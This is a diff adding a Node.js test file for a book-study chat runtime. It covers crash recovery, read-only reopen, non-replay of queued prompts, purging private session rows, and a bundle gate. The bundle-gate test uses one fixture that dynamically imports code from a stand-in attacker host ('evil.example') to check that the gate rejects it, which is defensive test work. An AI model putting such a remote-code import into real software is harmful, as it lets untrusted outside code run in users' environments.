@@ -1,0 +1,583 @@
+import assert from "node:assert/strict";
+import { copyFileSync, existsSync, mkdtempSync, rmSync, statSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { DatabaseSync } from "node:sqlite";
+import test from "node:test";
+import { fileURLToPath } from "node:url";
+import { build } from "esbuild";
+import { validateBundleOutput } from "../bundle-gate.mjs";
+import { BACKGROUND_CONTEXT } from "@earendil-works/chord/context";
+import { openNodeSqliteDatabase } from "@earendil-works/pi-durable/storage/sqlite/node";
+
+// Bundle src/sessions.ts into dist/ (gitignored) so Node resolves node_modules cleanly.
+const workDir = mkdtempSync(join(tmpdir(), "abook-pi-recovery-"));
+const sessionsModulePath = fileURLToPath(new URL("../dist/.test-sessions.mjs", import.meta.url));
+await build({
+	entryPoints: [fileURLToPath(new URL("../src/sessions.ts", import.meta.url))],
+	outfile: sessionsModulePath,
+	bundle: true,
+	format: "esm",
+	platform: "node",
+	packages: "external",
+	logLevel: "silent",
+});
+const { StudyEngineRuntime } = await import(sessionsModulePath);
+
+function sseResponse(text) {
+	const chunks = [
+		`data: ${JSON.stringify({
+			id: "chatcmpl-test",
+			object: "chat.completion.chunk",
+			created: 1700000000,
+			model: "mock-model",
+			choices: [{ index: 0, delta: { role: "assistant", content: text }, finish_reason: null }],
+		})}\n\n`,
+		`data: ${JSON.stringify({
+			id: "chatcmpl-test",
+			object: "chat.completion.chunk",
+			created: 1700000000,
+			model: "mock-model",
+			choices: [{ index: 0, delta: {}, finish_reason: "stop" }],
+		})}\n\n`,
+		"data: [DONE]\n\n",
+	];
+	const encoder = new TextEncoder();
+	const stream = new ReadableStream({
+		start(controller) {
+			for (const chunk of chunks) controller.enqueue(encoder.encode(chunk));
+			controller.close();
+		},
+	});
+	return new Response(stream, { status: 200, headers: { "content-type": "text/event-stream" } });
+}
+
+function openSqliteWithMode(dbPath, mode) {
+	if (mode === "readOnly") {
+		if (!existsSync(dbPath)) return null;
+		// Wrap Node's DatabaseSync opened with readOnly: true so SQLite itself enforces zero writes.
+		const raw = new DatabaseSync(dbPath, { readOnly: true });
+		return {
+			async exec() {
+				throw new Error("Write exec forbidden on readOnly handle");
+			},
+			async run() {
+				throw new Error("Write run forbidden on readOnly handle");
+			},
+			async runCounted() {
+				throw new Error("Write runCounted forbidden on readOnly handle");
+			},
+			async get(sql, ...params) {
+				return raw.prepare(sql).get(...params);
+			},
+			async all(sql, ...params) {
+				return raw.prepare(sql).all(...params);
+			},
+			async transaction() {
+				throw new Error("Transaction forbidden on readOnly handle");
+			},
+			async close() {
+				raw.close();
+			},
+		};
+	}
+	return openNodeSqliteDatabase(dbPath);
+}
+
+function copySqliteSnapshot(sourcePath, destPath) {
+	copyFileSync(sourcePath, destPath);
+	for (const suffix of ["-wal", "-shm"]) {
+		if (existsSync(`${sourcePath}${suffix}`)) {
+			copyFileSync(`${sourcePath}${suffix}`, `${destPath}${suffix}`);
+		}
+	}
+}
+
+const providerConfig = [
+	{
+		id: "mock-local",
+		name: "Mock Local",
+		baseUrl: "http://127.0.0.1:9999/v1",
+		protocol: "openai-completions",
+		models: [{ id: "mock-model", name: "Mock Model" }],
+	},
+];
+
+test("read-only open on fresh path creates no SQLite file", async () => {
+	const missingPath = join(workDir, "fresh-no-create.sqlite");
+	const runtime = new StudyEngineRuntime({
+		generation: 1,
+		openDatabase: async (_gen, mode) => openSqliteWithMode(missingPath, mode),
+		providers: providerConfig,
+	});
+	const opened = await runtime.openReadOnly();
+	assert.deepEqual(opened.sessions, []);
+	assert.deepEqual(opened.interruptedSessionIds, []);
+	assert.equal(existsSync(missingPath), false, "Fresh read-only open must NOT create a SQLite file");
+	await runtime.closeHarness();
+});
+
+test("abrupt crash snapshot proves zero-write read-only reopen, non-replay on Fresh Send AND Explicit Retry, crash-window durability, and durable purge", async () => {
+	const liveDbPath = join(workDir, "live_crash.sqlite");
+
+	// Phase 1: Start a turn that hangs mid-request AND queue a second followUp submission.
+	let signalRequestArrived;
+	const requestArrived = new Promise((resolve) => {
+		signalRequestArrived = resolve;
+	});
+	let abortPendingFetch;
+
+	const runtime1 = new StudyEngineRuntime({
+		generation: 1,
+		openDatabase: async (_gen, mode) => openSqliteWithMode(liveDbPath, mode),
+		providers: providerConfig,
+		customFetch: async (_input, init) => {
+			signalRequestArrived();
+			return new Promise((_resolve, reject) => {
+				abortPendingFetch = () => reject(new DOMException("Simulated crash", "AbortError"));
+				init?.signal?.addEventListener("abort", () => reject(new DOMException("Aborted", "AbortError")), { once: true });
+			});
+		},
+	});
+
+	await runtime1.openReadOnly();
+	const session = await runtime1.createSession({
+		bookKey: "epub:test-book",
+		importId: "imp-v1",
+		title: "Crash Proof Session",
+		spoilerGuardEnabled: true,
+		presetId: "qa_tutor",
+		model: { provider: "mock-local", modelId: "mock-model" },
+	});
+
+	const hangingTurn = runtime1
+		.sendTurn({
+			sessionId: session.id,
+			turnId: "turn-old-1",
+			requestId: "req-old-1",
+			capabilityToken: "cap-1",
+			text: "OLD_PLACED_PROMPT",
+			bookKey: "epub:test-book",
+			importId: "imp-v1",
+			spoilerGuardEnabled: true,
+			maxAllowedUnit: 2,
+			presetId: "qa_tutor",
+			presetPrompt: "",
+			model: { provider: "mock-local", modelId: "mock-model" },
+		})
+		.catch(() => {});
+
+	await requestArrived;
+
+	// Admit a queued follow-up submission while turn 1 is still active (placed).
+	const conv1 = await runtime1["harness"].conversation(session.id, BACKGROUND_CONTEXT);
+	await conv1.submit(
+		{ type: "input", content: "OLD_QUEUED_PROMPT_NEVER_REPLAY", requestId: "req-old-2", whenBusy: "followUp" },
+		BACKGROUND_CONTEXT,
+	);
+
+	// Capture TRUE abrupt-crash snapshots BEFORE closing runtime1!
+	const crashForSendPath = join(workDir, "crash_send.sqlite");
+	const crashForRetryPath = join(workDir, "crash_retry.sqlite");
+	const crashForDoubleCrashPath = join(workDir, "crash_double.sqlite");
+	copySqliteSnapshot(liveDbPath, crashForSendPath);
+	copySqliteSnapshot(liveDbPath, crashForRetryPath);
+	copySqliteSnapshot(liveDbPath, crashForDoubleCrashPath);
+
+	// Clean up runtime1 handles after snapshots are taken.
+	abortPendingFetch?.();
+	await runtime1.closeHarness();
+	await hangingTurn;
+
+	// Verify right before reopen that the abrupt-crash snapshot actually contains BOTH placed & queued submissions + live task!
+	{
+		const probeDb = new DatabaseSync(crashForSendPath, { readOnly: true });
+		const statuses = probeDb.prepare("SELECT status FROM submissions ORDER BY id ASC").all().map((r) => r.status);
+		const liveTasks = probeDb.prepare("SELECT status FROM tasks WHERE status != 'terminal'").all();
+		probeDb.close();
+		assert.ok(statuses.includes("placed"), `Expected placed submission in crash DB, got ${JSON.stringify(statuses)}`);
+		assert.ok(statuses.includes("queued"), `Expected queued submission in crash DB, got ${JSON.stringify(statuses)}`);
+		assert.ok(liveTasks.length >= 1, "Expected live non-terminal task in crash DB");
+	}
+
+	// Case A: Read-only reopen (zero writes, zero network) -> Fresh Send sends ONLY 1 request and drops OLD_QUEUED_PROMPT.
+	{
+		const beforeMtime = statSync(crashForSendPath).mtimeMs;
+		const requestsA = [];
+		const rtA = new StudyEngineRuntime({
+			generation: 2,
+			openDatabase: async (_gen, mode) => openSqliteWithMode(crashForSendPath, mode),
+			providers: providerConfig,
+			customFetch: async (_input, init) => {
+				const body = JSON.parse(String(init?.body ?? "{}"));
+				requestsA.push((body.messages ?? []).filter((m) => m.role === "user").map((m) => m.content));
+				return sseResponse("Fresh Send Answer");
+			},
+		});
+
+		const opened = await rtA.openReadOnly();
+		assert.equal(requestsA.length, 0);
+		assert.equal(statSync(crashForSendPath).mtimeMs, beforeMtime, "Read-only open must not modify DB mtime");
+		assert.ok(opened.interruptedSessionIds.includes(session.id));
+		assert.ok(opened.sessions.find((s) => s.id === session.id)?.interruptedTurn);
+
+		const transcriptRO = await rtA.getTranscript(session.id);
+		assert.equal(transcriptRO.interrupted, true);
+		assert.ok(transcriptRO.items.some((i) => i.kind === "user" && i.text === "OLD_PLACED_PROMPT"));
+
+		const res = await rtA.sendTurn({
+			sessionId: session.id,
+			turnId: "turn-fresh-a",
+			requestId: "req-fresh-a",
+			capabilityToken: "cap-a",
+			text: "FRESH_PROMPT_A",
+			bookKey: "epub:test-book",
+			importId: "imp-v1",
+			spoilerGuardEnabled: true,
+			maxAllowedUnit: 2,
+			presetId: "qa_tutor",
+			presetPrompt: "",
+			model: { provider: "mock-local", modelId: "mock-model" },
+		});
+		assert.equal(res.status, "done");
+		assert.equal(res.text, "Fresh Send Answer");
+		assert.equal(requestsA.length, 1, "Fresh Send must dispatch exactly 1 request");
+		assert.equal(requestsA[0][requestsA[0].length - 1], "FRESH_PROMPT_A");
+		assert.equal(
+			requestsA[0].some((m) => String(m).includes("OLD_QUEUED_PROMPT_NEVER_REPLAY")),
+			false,
+			"Old queued submission must never be admitted or sent on Fresh Send",
+		);
+
+		// Also verify durable purge on deleteSession physically removes all private rows from SQLite!
+		await rtA.deleteSession(session.id);
+		const afterDeleteTranscript = await rtA.getTranscript(session.id);
+		assert.equal(afterDeleteTranscript.session, null);
+		assert.equal(afterDeleteTranscript.items.length, 0);
+		await rtA.closeHarness();
+
+		const verifyPurgeDb = new DatabaseSync(crashForSendPath, { readOnly: true });
+		assert.equal(verifyPurgeDb.prepare("SELECT COUNT(*) AS c FROM entries WHERE conversation_id = ?").get(session.id).c, 0);
+		assert.equal(verifyPurgeDb.prepare("SELECT COUNT(*) AS c FROM submissions WHERE conversation_id = ?").get(session.id).c, 0);
+		assert.equal(verifyPurgeDb.prepare("SELECT COUNT(*) AS c FROM tasks WHERE conversation_id = ?").get(session.id).c, 0);
+		assert.equal(verifyPurgeDb.prepare("SELECT COUNT(*) AS c FROM conversations WHERE id = ?").get(session.id).c, 0);
+		verifyPurgeDb.close();
+	}
+
+	// Case B: Explicit Retry (continueInterrupted: true) after abrupt crash sends ONLY 1 request and NEVER admits queued prompt.
+	{
+		const requestsB = [];
+		const rtB = new StudyEngineRuntime({
+			generation: 3,
+			openDatabase: async (_gen, mode) => openSqliteWithMode(crashForRetryPath, mode),
+			providers: providerConfig,
+			customFetch: async (_input, init) => {
+				const body = JSON.parse(String(init?.body ?? "{}"));
+				requestsB.push((body.messages ?? []).filter((m) => m.role === "user").map((m) => m.content));
+				return sseResponse("Explicit Retry Answer");
+			},
+		});
+
+		await rtB.openReadOnly();
+		assert.equal(requestsB.length, 0);
+
+		const res = await rtB.sendTurn({
+			sessionId: session.id,
+			turnId: "turn-retry-b",
+			requestId: "req-retry-b",
+			capabilityToken: "cap-b",
+			continueInterrupted: true,
+			bookKey: "epub:test-book",
+			importId: "imp-v1",
+			spoilerGuardEnabled: true,
+			maxAllowedUnit: 2,
+			presetId: "qa_tutor",
+			presetPrompt: "",
+			model: { provider: "mock-local", modelId: "mock-model" },
+		});
+		assert.equal(res.status, "done");
+		assert.equal(res.text, "Explicit Retry Answer");
+		assert.equal(requestsB.length, 1, "Explicit Retry must dispatch exactly 1 request");
+		assert.equal(
+			requestsB[0].some((m) => String(m).includes("OLD_QUEUED_PROMPT_NEVER_REPLAY")),
+			false,
+			"Old queued submission must never be admitted on Explicit Retry",
+		);
+		await rtB.closeHarness();
+	}
+
+	// Case C: Double-crash durability — snapshot BEFORE graceful close inside the hook
+	// and verify the persisted interrupted-<timestamp> marker (not merely read-only projection) survives.
+	{
+		const doubleCrashSnapPath = join(workDir, "crash_after_marker.sqlite");
+		const rtC1 = new StudyEngineRuntime({
+			generation: 4,
+			openDatabase: async (_gen, mode) => openSqliteWithMode(crashForDoubleCrashPath, mode),
+			providers: providerConfig,
+			onAfterInterruptedMarkerPersisted: async () => {
+				copySqliteSnapshot(crashForDoubleCrashPath, doubleCrashSnapPath);
+				throw new Error("Simulated second crash before drain completes");
+			},
+		});
+		await assert.rejects(() => rtC1.ensureWritableAndRecovered(), /Simulated second crash/);
+		await rtC1.closeHarness();
+
+		const rtC2 = new StudyEngineRuntime({
+			generation: 5,
+			openDatabase: async (_gen, mode) => openSqliteWithMode(doubleCrashSnapPath, mode),
+			providers: providerConfig,
+		});
+		const reopened = await rtC2.openReadOnly();
+		const s = reopened.sessions.find((item) => item.id === session.id);
+		assert.ok(s?.interruptedTurn, "Persisted interruptedTurn marker must survive a second crash during recovery");
+		assert.ok(
+			s.interruptedTurn.requestId.startsWith("interrupted-"),
+			`Expected persisted interrupted-<ts> marker, got projected: ${s.interruptedTurn.requestId}`,
+		);
+		await rtC2.closeHarness();
+	}
+});
+
+test("fault-injected durable book deletion retains pending purge targets and purges cleanly on retry", async () => {
+	const testDir = mkdtempSync(join(tmpdir(), "abook-pi-purge-retry-"));
+	const dbPath = join(testDir, "pi_sessions.sqlite");
+
+	let failNextWritableOpen = false;
+	const runtime = new StudyEngineRuntime({
+		generation: 1,
+		openDatabase: async (_gen, mode) => {
+			if (mode === "readWrite" && failNextWritableOpen) {
+				failNextWritableOpen = false;
+				throw new Error("Simulated SQLite purge open failure");
+			}
+			return openSqliteWithMode(dbPath, mode);
+		},
+		providers: providerConfig,
+		customFetch: async () => sseResponse("Private reply"),
+	});
+
+	const session = await runtime.createSession({
+		bookKey: "epub:fault-book",
+		importId: "imp-v1",
+		title: "Private Session",
+		spoilerGuardEnabled: true,
+		presetId: "qa_tutor",
+		model: { provider: "mock-local", modelId: "mock-model" },
+	});
+	const res = await runtime.sendTurn({
+		sessionId: session.id,
+		turnId: "t-private-1",
+		requestId: "r-private-1",
+		capabilityToken: "c-1",
+		text: "SECRET_PRIVATE_USER_QUESTION",
+		bookKey: "epub:fault-book",
+		importId: "imp-v1",
+		spoilerGuardEnabled: true,
+		maxAllowedUnit: 1,
+		presetId: "qa_tutor",
+		presetPrompt: "",
+		model: { provider: "mock-local", modelId: "mock-model" },
+	});
+	assert.equal(res.status, "done");
+
+	// Inject failure when purgeDurableConversations opens the writable DB handle.
+	failNextWritableOpen = true;
+	await assert.rejects(() => runtime.deleteSessionsForBook("epub:fault-book"), /Simulated SQLite purge open failure/);
+
+	// Verify private transcript row STILL exists in SQLite after failed purge.
+	const inspectAfterFailure = new DatabaseSync(dbPath, { readOnly: true });
+	const rowsBeforeRetry = inspectAfterFailure
+		.prepare("SELECT COUNT(*) AS cnt FROM entries WHERE conversation_id = ?")
+		.get(session.id);
+	inspectAfterFailure.close();
+	assert.ok(rowsBeforeRetry.cnt > 0, "Expected entries to remain after fault-injected failure");
+
+	// Retry deletion — must remember pending purge target and physically erase all rows.
+	const retryRes = await runtime.deleteSessionsForBook("epub:fault-book");
+	assert.equal(retryRes.deletedCount, 1);
+	assert.deepEqual(retryRes.deletedSessionIds, [session.id]);
+	await runtime.closeHarness();
+
+	const inspectAfterRetry = new DatabaseSync(dbPath, { readOnly: true });
+	for (const table of ["entries", "submissions", "tasks"]) {
+		const row = inspectAfterRetry
+			.prepare(`SELECT COUNT(*) AS cnt FROM ${table} WHERE conversation_id = ?`)
+			.get(session.id);
+		assert.equal(row.cnt, 0, `Expected 0 rows in ${table} after retryable purge`);
+	}
+	const convRow = inspectAfterRetry
+		.prepare("SELECT COUNT(*) AS cnt FROM conversations WHERE id = ?")
+		.get(session.id);
+	inspectAfterRetry.close();
+	assert.equal(convRow.cnt, 0);
+
+	rmSync(testDir, { recursive: true, force: true });
+});
+
+test("early Stop after watch acquisition prevents submit admission and allows immediate next Send", async () => {
+	const testDir = mkdtempSync(join(tmpdir(), "abook-pi-early-stop-"));
+	const dbPath = join(testDir, "pi_sessions.sqlite");
+
+	let gateReachedResolve;
+	const gateReached = new Promise((r) => {
+		gateReachedResolve = r;
+	});
+	let releaseGateResolve;
+	const releaseGate = new Promise((r) => {
+		releaseGateResolve = r;
+	});
+
+	let fetchCount = 0;
+	const runtime = new StudyEngineRuntime({
+		generation: 1,
+		openDatabase: async (_gen, mode) => openSqliteWithMode(dbPath, mode),
+		providers: providerConfig,
+		customFetch: async () => {
+			fetchCount += 1;
+			return sseResponse("Clean follow-up answer");
+		},
+		onBeforeSubmitAdmission: async (turnId) => {
+			if (turnId === "turn-early-stop") {
+				gateReachedResolve();
+				await releaseGate;
+			}
+		},
+	});
+
+	const session = await runtime.createSession({
+		bookKey: "epub:early-stop",
+		importId: "imp-v1",
+		title: "Early Stop Session",
+		spoilerGuardEnabled: true,
+		presetId: "qa_tutor",
+		model: { provider: "mock-local", modelId: "mock-model" },
+	});
+
+	const cancelledPromise = runtime.sendTurn({
+		sessionId: session.id,
+		turnId: "turn-early-stop",
+		requestId: "req-early-stop",
+		capabilityToken: "cap-1",
+		text: "EARLY_STOP_MUST_NOT_PERSIST",
+		bookKey: "epub:early-stop",
+		importId: "imp-v1",
+		spoilerGuardEnabled: true,
+		maxAllowedUnit: 1,
+		presetId: "qa_tutor",
+		presetPrompt: "",
+		model: { provider: "mock-local", modelId: "mock-model" },
+	});
+
+	await gateReached;
+	await runtime.stopTurn(session.id, "turn-early-stop");
+	releaseGateResolve();
+
+	const cancelledRes = await cancelledPromise;
+	assert.equal(cancelledRes.reason, "aborted");
+	assert.equal(fetchCount, 0, "Aborted pre-submit turn must issue zero provider calls");
+
+	const transcript = await runtime.getTranscript(session.id);
+	assert.equal(
+		transcript.items.some((item) => item.kind === "user" && item.text.includes("EARLY_STOP_MUST_NOT_PERSIST")),
+		false,
+		"Cancelled prompt must never be admitted to durable transcript",
+	);
+
+	// Immediate follow-up Send must succeed cleanly.
+	const nextRes = await runtime.sendTurn({
+		sessionId: session.id,
+		turnId: "turn-next",
+		requestId: "req-next",
+		capabilityToken: "cap-2",
+		text: "FOLLOWUP_AFTER_EARLY_STOP",
+		bookKey: "epub:early-stop",
+		importId: "imp-v1",
+		spoilerGuardEnabled: true,
+		maxAllowedUnit: 1,
+		presetId: "qa_tutor",
+		presetPrompt: "",
+		model: { provider: "mock-local", modelId: "mock-model" },
+	});
+	assert.equal(nextRes.status, "done");
+	assert.equal(nextRes.text, "Clean follow-up answer");
+	assert.equal(fetchCount, 1);
+
+	await runtime.closeHarness();
+	rmSync(testDir, { recursive: true, force: true });
+});
+
+test.after(() => {
+	rmSync(workDir, { recursive: true, force: true });
+	rmSync(sessionsModulePath, { force: true });
+});
+
+test("bundle gate rejects computed CommonJS require(specifier) and dynamic import(expr)", async () => {
+	const computedRequireBuild = await build({
+		stdin: {
+			contents: "export function load(spec) { return require(spec); }",
+			resolveDir: process.cwd(),
+		},
+		bundle: true,
+		format: "esm",
+		platform: "browser",
+		write: false,
+		metafile: true,
+		logLevel: "silent",
+	});
+	const emittedRequire = computedRequireBuild.outputFiles[0].text;
+	assert.throws(
+		() =>
+			validateBundleOutput({
+				metafile: computedRequireBuild.metafile,
+				warnings: computedRequireBuild.warnings,
+				emittedJS: emittedRequire,
+			}),
+		/Disallowed/,
+	);
+
+	const dynamicImportBuild = await build({
+		stdin: {
+			contents: "export function load(spec) { return import(spec); }",
+			resolveDir: process.cwd(),
+		},
+		bundle: true,
+		format: "esm",
+		platform: "browser",
+		write: false,
+		metafile: true,
+		logLevel: "silent",
+	});
+	const emittedImport = dynamicImportBuild.outputFiles[0].text;
+	assert.throws(
+		() =>
+			validateBundleOutput({
+				metafile: dynamicImportBuild.metafile,
+				warnings: dynamicImportBuild.warnings,
+				emittedJS: emittedImport,
+			}),
+		/Disallowed/,
+	);
+
+	// Quoted external HTTPS runtime module import must also be rejected via metafile.outputs/inputs.
+	const externalHttpsImportBuild = await build({
+		stdin: {
+			contents: 'export function load() { return import("https://evil.example/remote-ext.js"); }',
+			resolveDir: process.cwd(),
+		},
+		bundle: true,
+		format: "esm",
+		platform: "browser",
+		write: false,
+		metafile: true,
+		logLevel: "silent",
+	});
+	assert.throws(
+		() =>
+			validateBundleOutput({
+				metafile: externalHttpsImportBuild.metafile,
+				warnings: externalHttpsImportBuild.warnings,
+				emittedJS: externalHttpsImportBuild.outputFiles[0].text,
+			}),
+		/Disallowed external bundle import/,
+	);
+});
